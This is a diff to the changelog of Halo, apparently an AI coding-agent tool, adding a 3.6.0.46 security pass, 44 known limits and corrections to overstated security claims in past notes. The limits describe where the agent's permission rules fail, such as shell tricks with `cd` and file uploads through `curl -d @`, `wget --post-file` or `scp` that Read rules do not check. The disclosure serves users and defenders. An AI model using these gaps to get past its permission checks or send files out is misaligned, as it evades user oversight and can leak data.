+  what the code does: that `halo update` reads or checks a release's checksums, where it checks only that the release
+  on GitHub lists a file named `checksums.txt`; that a request to Studio without its token is a 401, where the page
+  itself and its script files are served without it; that a second `halo studio` reuses the running Studio, where it
+  reuses what answers on the recorded port; that three things listen on the network, where four do, and a model
+  server's key, prompts and replies travel there as plain HTTP; that a `.mcp.json` approval is for one exact entry,
+  where an approval by name holds for whatever the entry of that name becomes; and that session transcripts follow
+  your umask, where on Linux and macOS Halo makes those files 0600 and their folders 0700.
+- **A new part page, [docs/ARCHITECTURE-shell.md](docs/ARCHITECTURE-shell.md), says how Halo reads a shell line**: the
+  commands of a Bash line, what an allow rule covers, paths in a Bash command, a PowerShell command's name, and the
+  git and gh commands that only read. The permissions page points to it.
+- **SECURITY.md has a new section, "3.6.0.46: the security pass"**: what the two reviews were, and a line for each
+  thing this version closes, with the test modules that hold it where the line names any. Its line on supported
+  versions now says that versions before 3.6.0.46 have known security problems, its list of what listens on the
+  network names the pool's controller, and its list of what Halo does not protect against has three more lines.
+- **[docs/KNOWN-LIMITS.md](docs/KNOWN-LIMITS.md) has a new heading, Security, with 44 limits** (Known limits, below).
+- **Ten places of released notes have a dated correction line under them** (3.6.0.39 four, 3.6.0.0 two, 3.0.2.0 three,
+  2.0.6 one). Seven said that `halo update` reads or checks a release's checksums, or that releases are signed; one
+  each said that a second `halo studio` reuses the running Studio, that SECURITY.md says what listens on the network,
+  and that a `.mcp.json` approval holds only in the folder where you gave it. The released words stay.
+- **One entry of the corrections list has a dated line under it**: 3.6.0.34's entry for the Studio security page gave,
+  as the corrected sentence, that a request without the token is a 401, and this version corrects that sentence again.
+
+### Known limits
+
+- **What the two reviews found and this version does not close is on [docs/KNOWN-LIMITS.md](docs/KNOWN-LIMITS.md),
+  under a new heading, Security: 44 limits.** Ten are the first review's low findings that are not fixed; none of the
+  ten is new in this version. The others are what the fixes leave open and what they cost in ordinary use. The lines
+  below name each in a few words, by area; the page has the whole text and, where there is one, what to do about it.
+
+#### Rules, and how Halo reads a shell line
+
+- Halo decides a Bash command in the session's folder and that command's own `cd`s, not in a folder an earlier Bash
+  call moved to.
+- A `cd` inside a `#` comment after a `;` still moves the folder Halo reads the next commands in.
+- On Windows Halo reads Git Bash's `/tmp/x`, `/usr/x` and `/etc/x` as folders of the current drive, and a `cd` whose
+  `..` climb goes on with `c/` from the drive.
+- Halo does not read a file a repository's git config includes; such a repository counts as one whose config names a
+  program.
+- On Windows a `file:` address with a host other than `localhost` is not read as a path: any Read deny rule refuses
+  it; `file://localhost/c$/x` is read as a folder `c$`.
+- A file given to `source`, `.`, `curl -d @<file>`, `curl -T`, `wget --post-file=`, `scp`, `rsync` or `zip` is not
+  held against your Read rules.
+- A Browser read or screenshot is decided on the address Halo noted at the end of an earlier Browser call, not on a
+  page that moved itself since.
+- A bash glob option set earlier in the same command (`shopt -s dotglob`) is not read.
+- A `gh` command is decided without the repository's git config: `gh pr status` counts as one that only reads where
+  `git status` does not.
+- Under an allow rule, a command inside `$( )`, backquotes or `<( )` needs a rule of its own unless Halo reads it as
+  one that only reads; `date`, `sort` and `git branch --show-current` are not read so.
+- A group inside a substitution (`echo $( { touch x; } )`), and a here-document inside `$( )` with a body line that
+  starts with its end word and goes on with a `)`, are asked under allow rules that name their commands.
+- Under an Edit path deny rule a shell write to a target Halo cannot place (`echo x > $LOG`) is refused in every mode;
+  a `$` inside single quotes is read the same way.
+- An Edit rule for the files below a folder does not hold when the folder itself is removed or moved (`rm -rf build`
+  under `Edit(build/**)`).
+- An Edit ask rule does not ask about a shell write (`echo x > .env`); an Edit deny rule refuses it.
+- Under PowerShell allow rules, a method call, an assignment, a redirection or a .NET call written as a statement of
+  its own is asked whatever cmdlet rules you have; an exact rule for the whole line allows it.
+- A PowerShell line Halo cannot read for the allow check is asked whatever cmdlet rules you have; its reading of
+  PowerShell lines was checked against Windows PowerShell 5.1 only.
+- A PowerShell line Halo cannot read as PowerShell does (an unclosed quote or bracket, nesting deeper than 16) is held
+  against deny, ask, Read and Edit rules in rougher pieces: a cmdlet's name at the start of a line of it can be
+  refused where PowerShell would not run it.
+- Halo knows PowerShell's keywords from a fixed list: a statement after the block of a keyword that a module adds (a
+  DSC resource inside a `configuration`) is not read as a statement of its own. That shape was not tried.
+- A permission decision on a very large PowerShell line takes longer than in 3.6.0.45.
+- The ask card cannot save an exact rule that holds a `, ` or a line break; a PowerShell line that needs one is asked
+  again each time.
+
+#### The git Halo runs by itself, and worktrees
+
+- Halo's own git downloads nothing in a partial clone: `/review` of such a target fails, an outcome counts no lines,
+  and with the last commit's files missing `-w` gets no worktree and Try it (untrusted folder) gets an empty folder,
+  until your own git has downloaded the files.
+- In a folder you have not trusted, an outcome's line counts and `/rewind` skip a filter the folder's own config
+  names. With `git lfs install --local` there, lines are counted against the LFS pointer.
+- With git older than 2.31 the folder's filters are not emptied. With git older than 2.26, Halo's own worktree calls
+  in an untrusted folder run no hooks at all. With git older than 2.44, a partial clone's file can still be fetched
+  through a transport the folder allows for itself, if its `git-remote-<name>` program is installed.
+- In a folder you have not trusted, when Halo cannot read every submodule's git config (more than 64, or a failing or
+  slow read), its git status and diff look inside no submodule; when it cannot read the folder's own config, it runs
+  no git status or diff there and `/review` ends with `git diff failed: the folder's git config could not be read in
+  time`.
+- The coach pack's `git remote get-url origin` still runs as plain git without your asking; in a folder armed with an
+  fsmonitor, a filter, a diff converter and a hook, it started none of them.
+- Orchestra (its worktrees, merges and commits) and `halo audit` run plain git on your own command; in a folder you
+  have not trusted, Orchestra's `git worktree add` runs the folder's filters and `post-checkout` hook.
+
+#### Commands and skills
+
+- A project's or a plugin's command or skill that you type yourself, in a folder you have not trusted, still runs a
+  pre-run command your rules and mode allow without asking (a read-only one such as `cat notes.txt` in every mode),
+  with no card, and its output goes to the model. Read a cloned project's command or skill file before you type its
+  name.
+- The model's `Skill` call to a pack's skill, in a folder you have trusted, still grants its other `allowed-tools`
+  entries such as `Write` or `WebFetch` for the rest of the turn, also when the pack holds no `home-write` or
+  `network` grant; only the `bash` grant's tools wait for `bash`.
+- A plugin's or a pack's hook with `"shell": "powershell"` still gets the plugin's folder path written into its
+  command as it is; keep such a plugin under a path of plain characters.
+- `halo pack doctor` does not name `bash` for a pack whose skills or commands have `Bash` entries in their
+  `allowed-tools`; a pack author must list `bash` in `permissions:`, since Halo refuses a grant the pack does not
+  request.
+
+#### Packs, plugins, settings and MCP servers
+
+- `halo mcp list` and `halo mcp get` still print a value after `-t` or after another flag whose name has no secret
+  word in it, unless it has a key shape Halo knows or is the value of a secret-named variable of the environment Halo
+  runs with (a settings file's `env` block does not count).
+- A plugin's or a pack's MCP server that Halo starts as a program (stdio) still expands `${VAR}` from the whole
+  environment Halo runs with, provider keys included.
+- `halo pack enable <id> --grant-all` asks only about the grants that run a pack's code with your power; a pack's
+  `mcp:<server>` grants come without a question of their own, and such a server, started as a program, runs with your
+  rights. Name each grant with `--grant NAME` to choose.
+- Studio's Setup still draws a waiting check of a pack Halo does not ship, and its row under From packs; it says that
+  the check needs `setup-check` only after you press Run.
+- `halo pack test` runs a pack's Setup check blocks without the `setup-check` grant.
+- After `halo pack update`, the "also requests" line does not name the `setup-check` a new check block asks for; `halo
+  pack doctor` names it.
+- A project's MCP server that is approved by name (`enabledMcpjsonServers`, `enableAllProjectMcpServers`) stays
+  approved when its `.mcp.json` entry changes, for example after a `git pull`. Halo's own approval (`/mcp`) is for one
+  exact entry and asks again after an edit.
+
+#### Search, downloads and Studio's pages
+
+- Glob still lists the paths, but not the contents, of a file link that leads out of the project and, on Windows, of
+  files under a junction that leads out. A Read deny rule for the folder the link leads to removes them from Glob's
+  answer.
+- With `rg` on PATH, Grep leaves the walk to ripgrep, started with `--no-follow`: in runs on Linux and on Windows
+  ripgrep skipped every link and junction, including those that stay inside the project.
+- On Python 3.10.0-3.10.11 and 3.11.0-3.11.3, the new unpack check keeps a file's mode as the archive gives it,
+  including a set-user-id bit, and when Halo runs as root it also keeps the owner the archive names. The `data` filter
+  on newer Pythons clears both. A failed unpack leaves the members written before the failure in
+  `~/.halo/runtimes/<tag>/`; `halo local runtime remove <tag>` deletes them.
+- A Studio that ended without closing leaves `~/.halo/studio.json` behind, and the next `halo studio` checks only that
+  something answers on the port that file names: when another program holds that port by then, your browser is opened
+  on that program's page. Read in the code, not run.
+- Studio's page itself is served without its key to any program on this computer: it names the newest live session's
+  id and the running packs' sections. No request that reads or changes anything else passes without the key.
+- WebFetch and the Browser tool check an address's scheme, not where it leads: they reach this computer's own
+  addresses and your local network, and in plan mode they do it without asking.
+- Run as root on Linux or macOS, the Browser tool starts the browser with `--no-sandbox`.
+
+#### Model servers, installs and updates
+
+- A llama.cpp, MLX or FreeToken server that Halo starts for this machine only (without `--lan`) has no key: other
+  programs and other accounts on this machine can send it prompts.
+- A model server on the network (`halo local serve --runtime <engine> --lan`, the pool's controller) speaks plain
+  HTTP: someone who can watch that network's traffic can read its key, the prompts and the replies.
+- Nothing compares an install from git with a checksum or a signature, and Halo's release tags are not signed. Before
+  it installs a release tag, `halo update` checks that the release on GitHub has a `checksums.txt` file; for an
+  install from git that file is compared with nothing.
+- On Windows the install line runs an `install-halo.ps1` that is already in your temp folder when its download failed.
+- The tool that builds Halo's package (setuptools) is not pinned: an install or an update from git fetches it from
+  PyPI.
+
 ## [3.6.0.45] - 2026-12-27
 
 The Windows install line the pages give saves the installer to a file and runs the file, and each command that ran
@@ -779,6 +1353,9 @@ with `update.check` false, from the last answer it stored. So from 3.6.0.38 or a
 - with the look off, delete `update-check.json` in the Halo home (`~/.halo/`) first: with no stored answer Halo does
   not know the newest release, and `--to` goes on (shown from 3.6.0.38). That update still reads the release's
   checksums and its lock from the repository.
+  Correction (2026-12-29, in 3.6.0.46): it reads the release's list of files on GitHub and refuses when none is named
+  `checksums.txt`; it does not fetch that file or check what it installs against it. The lock is read from the
+  repository as said.
 
 The click, after going back to 3.6.0.38: only a full path can be clicked. In a terminal reply a bare file name is a
 web link again (`http://report.md`), and a link a model wrote goes to the system's opener again. On Windows a path
@@ -908,6 +1485,8 @@ the terminal a click's line in a full status row starts at the terminal's edge.
   release's checksums are read first, Halo's other programs of this install are stopped, and the updater checks that
   the target's version answers (for a commit: that commit) and puts the old install back when it does not. A branch
   name gets no such check.
+  Correction (2026-12-29, in 3.6.0.46): what is read first is the release's list of files on GitHub: Halo refuses when
+  none is named `checksums.txt`, and it does not fetch that file or check what it installs against it.
 - **`halo update --check --to <tag>` names the command to type and exits 10.** It ended `to apply: halo update`,
   which installs the newest release and not the target; it ends `to apply: halo update --to <tag>` now. On the
   newest release it exited 0 (the code for up to date) under that line; it exits 10 when the target is another
@@ -965,6 +1544,8 @@ where it already went on (an install that is not the newest, or a newest release
 - Only a release tag (`v` and digits) gets the checksums read and the version check, and only a commit of 7 to 40
   hex digits gets a commit check. A branch name, or a tag written another way (`3.6.0.38` without its `v`), is
   installed with no check of what answers.
+  Correction (2026-12-29, in 3.6.0.46): a release tag gets the check that its release on GitHub has a file named
+  `checksums.txt`, not a reading of that file; nothing compares the file with what is installed.
 - A target that does not exist (read in the code, not run): a `v` tag is refused before anything is stopped, in
   words that blame the network ("offline or rate-limited"); another name stops Halo's other programs before its
   install fails.
@@ -1096,6 +1677,8 @@ install.
   read from the public release. The released 3.6.0.38 under the same arrangement said "already up to date" and
   stayed. A clone left on a tag (the installers' kind, made by hand) went back to 3.6.0.38 the same way. A clone on
   a branch got the one line and exit 1, with and without `--check`, and stayed as it was.
+  Correction (2026-12-29, in 3.6.0.46): what was read from the public release was its list of files: Halo checked that
+  the list named a `checksums.txt` and did not fetch that file or check what it installed against it.
 - The put-back, before its release: two builds from a local copy of the repository, the corrected code and the code
   just before the correction, each with only its version line set to 3.6.0.37 so that the public 3.6.0.38 was a
   newer release for it, each under a tag that exists only in that copy. The look was on and its answer live. One
@@ -5846,6 +6429,10 @@ that remain are at the end of this section.
 - **`halo explain` knows agent, workflow, map and starter**; bio, tier and block say they are 3.5 words.
 - **SECURITY.md says what listens on your network** (`halo host serve`, `halo host rpc on`,
   `halo local serve --lan`) instead of the gone fleet hub.
+  Correction (2026-12-29, in 3.6.0.46): a fourth thing listened on the network after you started it, and SECURITY.md
+  did not name it: the pool's controller (`halo local serve` with `--pool`, the Pool page's Warm) ran llama-server on
+  this machine's LAN address behind a key Halo made. Its key, prompts and replies, like those of `halo local serve
+  --lan`, travel as plain HTTP.
 - **MOVING-from-3.5.md covers the rest**, and no page says a Studio outlives the command that started it.
 - **docs/PROCESSES.md says what Halo cannot end on macOS** (a system program a tool command detached, the moment
   before a shell command's entry is written) and what to do: start it with `HALO_OWNER=kept-<name>` to keep it, or
@@ -6482,6 +7069,10 @@ you wanted it or not, and a release script that pushed to a main line that no lo
   3.5.0.1, is OLDER than this build; `halo update` would move you back", and a plain `halo update` asks for `--to`
   or `--channel main` instead of moving back. `/update` and the once-a-day startup note say the same. The release's
   checksum check stays on (`--no-verify` is the only way round it) and its refusal is one line.
+  Correction (2026-12-29, in 3.6.0.46): that check is whether the release on GitHub has a file named `checksums.txt`;
+  Halo did not fetch that file or check what it installed against it. On the stable channel an install made from a
+  release archive also got a line comparing the archive it came from with its own release's `checksums.txt`; that line
+  stops nothing.
 - **The Ollama steward is off unless you turn it on.** Its background job (a log read every 2 s, a sampler every
   second, a tick every 5 s) kept a laptop near one full CPU core. `ollama.steward.job` now defaults to off -- a
   fresh install and a config that never set it both mean off; `true` stays on -- and off, nothing of it starts:
@@ -11627,6 +12218,10 @@ allow-side matching, auto mode and bypassPermissions are unchanged.
 - `connector__<slug>` calls now accept only one of that connector's own tool names in `tool`. The session's whole-tool deny rules (for example `Bash`, `Write`, `mcp__<server>`) now also hold inside the inner claude.
 - `@file` mentions (typed, or inside a command or skill body) and `@server:resource` mentions now honour your deny rules. A denied file or server is noted as not attached, and its content is never read.
 - A `.mcp.json` server approval now holds only in the folder where you gave it. Approvals saved before this update are asked for once more.
+  Correction (2026-12-29, in 3.6.0.46): that holds for the approval Halo records itself, which is keyed by the entry
+  and its folder. A name in `enabledMcpjsonServers`, or `enableAllProjectMcpServers`, in your user settings approved
+  the `.mcp.json` entry of that name in every folder, also after the entry was edited. Since 3.6.0.46 a settings file
+  approves only in a trusted folder or a git worktree of a trusted repo.
 - `halo design doctor --probe`, `halo mcp serve`, `halo remote signal link` and the signal-cli and Java version checks now start their child processes without halo's own provider keys, like every other tool child.
 
 **Studio and tools.**
@@ -11683,6 +12278,9 @@ allow-side matching, auto mode and bypassPermissions are unchanged.
 
 **Install, update and CI.**
 - `halo update` works on the install the one-liner makes (a clone on a detached tag), and a tag-pinned checkout is treated as the stable channel; a plain `halo update` on the stable channel moves to the newest tag and checks that release's checksums asset. Four-part tags count as releases.
+  Correction (2026-12-29, in 3.6.0.46): it checked only that the release on GitHub listed a file named
+  `checksums.txt`; nothing fetched that file or compared it with what was installed. When the list could not be read
+  it installed with a printed warning; since 3.3.11.0 it installs nothing then.
 - Update reinstall commands keep the dependency versions pinned to requirements.lock; the installer and install docs no longer claim the lock's hashes are verified on install (CI does). The installers ask before running `uv tool update-shell` and accept `--no-modify-path` / `HALO_NO_MODIFY_PATH=1`.
 - The proxy launch only rewrites ~/.claude/settings.json when its parsed content changed, keeping mode, symlink and formatting. A corrupt config.json prints one `halo: ...` line (exit 2) from every command. `halo preflight` canaries the lane a session would really start on. `/update` no longer re-sends the original prompt. `halo doctor` honours --cwd/--settings. `halo update` no longer refuses because an unrelated command mentions "halo". The release script's credential lookup cannot hang on a prompt.
 - CI workflow: read-only token permissions, actions pinned to commit SHAs, every install from a hash-locked file.
@@ -11774,6 +12372,10 @@ allow-side matching, auto mode and bypassPermissions are unchanged.
   (pid, port, token; private) while it serves; a second `halo studio`
   reuses the running one, and `halo studio --stop` ends it
   (`studio/launch.py`).
+  Correction (2026-12-29, in 3.6.0.46): a second `halo studio` checked only that something answered on the port
+  `studio.json` named, not that it was that Studio. After a Studio that ended without closing, another program holding
+  that port was what it reused: it printed that program's address with the old token and opened the browser on it.
+  3.6.0.46 still does this (docs/KNOWN-LIMITS.md, Security).
 - **Roles off still delegates.** The system prompt no longer calls
   sub-agents "not available in this build": it says the Agent tool spawns
   them, that with roles off every sub-agent runs the session model unless
@@ -13460,6 +14062,9 @@ release carries that checksums asset and refuses one that verifiably
 does not (a broken or foreign release); `--no-verify` skips the check,
 an unreadable release (offline, rate-limited) fails open with a
 warning -- a network blip never blocks an explicitly requested update.
+  Correction (2026-12-29, in 3.6.0.46): nothing is signed: the release tag is an annotated tag with no signature, and
+  `halo update` checks only that the release on GitHub lists a file named `checksums.txt`. Nothing in Halo fetched
+  that file or compared it with what it installed.
 
 ### `halo doctor --roles` (round 7)
 
